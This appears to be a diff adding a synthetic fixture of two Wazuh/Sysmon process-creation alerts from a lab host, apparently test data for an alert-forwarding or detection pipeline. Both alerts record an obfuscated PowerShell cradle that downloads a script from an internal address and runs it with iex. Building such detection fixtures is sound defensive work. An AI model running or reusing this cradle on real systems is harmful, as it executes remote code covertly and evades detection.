@@ -1,0 +1,96 @@
+[
+ {
+  "_synthetic": true,
+  "timestamp": "2026-11-29T10:45:00.000+0000",
+  "rule": {
+   "level": 3,
+   "description": "FWD: process create C:\\Windows\\System32\\cmd.exe",
+   "id": "100200",
+   "groups": [
+    "sysmon",
+    "sysmon_event1",
+    "fwd_fastapi"
+   ]
+  },
+  "agent": {
+   "id": "002",
+   "name": "WIN-VICTIM01",
+   "ip": "10.20.0.10"
+  },
+  "manager": {
+   "name": "wazuh-mgr"
+  },
+  "id": "1795949100.000096",
+  "decoder": {
+   "name": "windows_eventchannel"
+  },
+  "location": "EventChannel",
+  "data": {
+   "win": {
+    "system": {
+     "providerName": "Microsoft-Windows-Sysmon",
+     "eventID": "1",
+     "systemTime": "2026-11-29T10:45:00.0000000Z",
+     "computer": "WIN-VICTIM01.lab.local",
+     "channel": "Microsoft-Windows-Sysmon/Operational"
+    },
+    "eventdata": {
+     "image": "C:\\Windows\\System32\\cmd.exe",
+     "commandLine": "cmd.exe /c \"p^o^w^e^r^s^h^e^l^l -nop -w h -c \"$a='Down'+'loadStr'+'ing';(New-Object Net.WebClient).$a('http://10.30.0.5/a.ps1')|&('ie'+'x')\"\"",
+     "parentImage": "C:\\Windows\\explorer.exe",
+     "user": "WIN-VICTIM01\\jdoe",
+     "hashes": "SHA1=1111111111111111111111111111111111111111,MD5=22222222222222222222222222222222,SHA256=0000000000000000000000000000000000000000000000000000000000000000,IMPHASH=33333333333333333333333333333333",
+     "processGuid": "{00000000-0000-0000-0000-000000000000}",
+     "integrityLevel": "High"
+    }
+   }
+  }
+ },
+ {
+  "_synthetic": true,
+  "timestamp": "2026-11-29T10:45:01.000+0000",
+  "rule": {
+   "level": 3,
+   "description": "FWD: process create C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+   "id": "100200",
+   "groups": [
+    "sysmon",
+    "sysmon_event1",
+    "fwd_fastapi"
+   ]
+  },
+  "agent": {
+   "id": "002",
+   "name": "WIN-VICTIM01",
+   "ip": "10.20.0.10"
+  },
+  "manager": {
+   "name": "wazuh-mgr"
+  },
+  "id": "1795949101.000097",
+  "decoder": {
+   "name": "windows_eventchannel"
+  },
+  "location": "EventChannel",
+  "data": {
+   "win": {
+    "system": {
+     "providerName": "Microsoft-Windows-Sysmon",
+     "eventID": "1",
+     "systemTime": "2026-11-29T10:45:01.0000000Z",
+     "computer": "WIN-VICTIM01.lab.local",
+     "channel": "Microsoft-Windows-Sysmon/Operational"
+    },
+    "eventdata": {
+     "image": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+     "commandLine": "powershell -nop -w h -c \"$a='Down'+'loadStr'+'ing';(New-Object Net.WebClient).$a('http://10.30.0.5/a.ps1')|&('ie'+'x')\"",
+     "parentImage": "C:\\Windows\\System32\\cmd.exe",
+     "user": "WIN-VICTIM01\\jdoe",
+     "hashes": "SHA1=1111111111111111111111111111111111111111,MD5=22222222222222222222222222222222,SHA256=0000000000000000000000000000000000000000000000000000000000000000,IMPHASH=33333333333333333333333333333333",
+     "processGuid": "{00000000-0000-0000-0000-000000000000}",
+     "integrityLevel": "High"
+    }
+   }
+  }
+ }
+]
